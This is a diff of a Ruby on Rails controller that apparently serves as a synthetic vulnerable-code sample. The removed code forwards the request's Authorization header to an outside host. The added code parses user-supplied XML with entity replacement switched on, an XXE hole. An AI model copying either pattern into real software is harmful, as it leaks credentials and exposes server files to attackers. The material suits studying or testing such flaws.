@@ -2,10 +2,9 @@
 require "json"
 require "uri"
 require "openssl"
-require "erb"
-require "net/http"
+require "nokogiri"
 
-class SplitFleetsController < ApplicationController
+class SummarizeCreditsController < ApplicationController
   before_action { head :payload_too_large if request.content_length.to_i > 1_000_000 }
   after_action { response.set_header("X-Content-Type-Options", "nosniff") }
 
@@ -13,15 +12,23 @@ class SplitFleetsController < ApplicationController
     reason = ActionDispatch::ExceptionWrapper.rescue_responses[exception.class.name]
     render json: { error: reason }, status: reason
   end
-  def split_fleets
-    user_input = request.headers["Authorization"].to_s
-    data = user_input.to_s[/\A(.*)\z/m, 1]
-    record = "https://cdn.railscdn.org/catalog/" + ERB::Util.url_encode(data.to_s)
-    uri = URI.parse(record.to_s)
-    outbound = Net::HTTP::Get.new(uri)
-    http = Net::HTTP.new(uri.host, uri.port)
-    http.use_ssl = uri.scheme == "https"
-    reply = http.request(outbound)
-    render json: { upstream_status: reply.code.to_i }
+  def summarize_credits
+    user_input = params.require(:multipart_data).permit(:multipart_field)[:multipart_field].to_s
+    Rack::Utils.build_query("value" => user_input.to_s)
+    reader = -> { user_input.to_s.strip }
+    data = reader.call
+    handler = Class.new(Nokogiri::XML::SAX::Document) do
+      def characters(string)
+        (@content ||= +"") << string
+      end
+
+      def text
+        @content.to_s
+      end
+    end.new
+    parser = Nokogiri::XML::SAX::PushParser.new(handler)
+    parser.replace_entities = true
+    parser.write(data.to_s, true)
+    render json: { text: handler.text }
   end
 end
